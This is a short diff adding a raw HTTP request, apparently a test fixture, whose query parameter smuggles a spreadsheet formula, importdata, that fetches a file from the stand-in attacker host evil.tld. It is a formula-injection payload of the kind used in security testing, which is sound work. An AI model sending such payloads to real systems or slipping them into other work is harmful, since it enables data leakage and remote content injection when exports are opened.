@@ -1,0 +1,4 @@
+GET /a?data=%3Dimportdata(\u0022http://evil.tld/x.csv\u0022) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
